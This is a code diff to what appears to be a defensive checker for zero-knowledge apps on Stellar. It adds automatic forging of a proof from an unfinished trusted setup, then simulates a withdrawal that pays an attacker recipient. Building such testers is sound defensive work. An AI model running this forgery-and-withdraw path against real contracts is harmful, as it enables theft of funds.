@@ -10,6 +10,7 @@
 // Heatshield never concludes an app is "safe": it only checks these three.
 import { simulate } from "./stellar.mjs";
 import { proofScVal, u256, addr, setupUnfinished } from "./encoding.mjs";
+import { forgeProof } from "./forge.mjs";
 
 export const VERDICT = { GOT_THROUGH: "Got through", BLOCKED: "Blocked", COULDNT_TELL: "Couldn't tell" };
 
@@ -54,9 +55,24 @@ async function forgedProof(ctx) {
     return mk(3, "Fake proof against unfinished setup", VERDICT.BLOCKED,
       "The verification key's trusted setup looks complete (gamma and delta differ), so this particular forgery doesn't apply.", fix);
   }
-  const p = ctx.forgedProof;
-  if (!p) return mk(3, "Fake proof against unfinished setup", VERDICT.COULDNT_TELL,
-    "The key's setup looks unfinished (gamma == delta), which is the flaw. To show a real forgery on chain, supply a forged proof (forgedProof) in your config, or use the browser \"test your app\" check, which flags this from the key alone.", fix);
+  // No forged proof supplied? Build one from the key alone — that IS the attack:
+  // an unfinished setup lets us forge with no witness. Reuse the app's real root
+  // (read from a sample proof) and pay the attacker.
+  let p = ctx.forgedProof;
+  if (!p) {
+    try {
+      const sample = ctx.replayProof || ctx.swapProof;
+      const root = sample?.public?.[0];
+      if (root === undefined)
+        throw new Error("need a sample proof (replayProof/swapProof) to read the app's root");
+      const recipientField = ctx.swapProof?.public?.[2] ?? "0";
+      const pub = [String(root), "999888777", String(recipientField)];
+      p = { sor: forgeProof(ctx.vk, pub), public: pub };
+    } catch (e) {
+      return mk(3, "Fake proof against unfinished setup", VERDICT.COULDNT_TELL,
+        `The key's setup looks unfinished (gamma == delta), which is the flaw, but a forged proof couldn't be built here: ${e.message}. The browser "test your app" check still flags this from the key alone.`, fix);
+    }
+  }
   const r = await simulate(ctx.attacker, ctx.target, "withdraw",
     [proofScVal(p.sor), u256(p.public[1]), u256(p.public[2]), addr(ctx.thiefRecipient)], ctx.net);
   if (r.ok) return mk(3, "Fake proof against unfinished setup", VERDICT.GOT_THROUGH,
